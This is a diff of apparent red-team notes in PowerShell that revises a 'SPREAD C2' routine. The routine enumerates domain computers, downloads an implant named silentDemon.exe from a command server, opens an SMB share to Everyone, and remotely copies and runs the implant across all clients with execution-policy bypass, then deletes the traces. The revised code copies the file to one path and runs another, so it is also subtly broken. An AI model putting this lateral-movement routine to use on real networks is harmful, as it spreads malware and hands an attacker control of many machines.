@@ -81,14 +81,25 @@ Invoke-Command -ComputerName PROD-01 -Credential $cred -ScriptBlock {
     shutdown /r /t 0
 } -ArgumentList $cred
 
-SPREAD C2:
+SPREAD C2 from any client:
+
+$hostname = (hostname.exe)
+$clients  = (([adsisearcher]"objectcategory=computer").findAll() | Foreach-Object { $_.Properties["name"]} | Where-Object { $_ -ne $hostname } )
+
+mkdir "C:\DataFolder" 
+Set-Location -Path "C:\DataFolder" 
+curl.exe -fL "http://172.16.50.169:8080/C2-app/PY-er/C2/silent_demon/EXE-er/silentDemon.exe" -o silentDemon.exe
+New-SmbShare -Name DataFolder -Path "C:\DataFolder" -FullAccess Everyone
+
 Invoke-Command -ComputerName $clients -Credential $cred -ScriptBlock {
-    param($c)
-    New-PSDrive -Name "Sysvol" -PSProvider FileSystem -Root "\\kingslanding.corp.nvidia.test\SYSVOL" -Credential $c
+    param($c, $h)
+    New-PSDrive -Name "DataFolder" -PSProvider FileSystem -Root "\\$h.corp.nvidia.test\DataFolder" -Credential $c
     Set-ExecutionPolicy -ExecutionPolicy Bypass -Scope Process -Force
-    Copy-item -Path "Sysvol:\silentDemon.exe" -Destination C:\silentDemon.exe
+    Copy-item -Path "DataFolder:\silentDemon.exe" -Destination C:\data.exe
     C:\silentDemon.exe
-} -ArgumentList $cred -ThrottleLimit 30
+} -ArgumentList $cred, $hostname -ThrottleLimit 30
+
+rm silentDemon.exe
 
 
 TO-EXE:
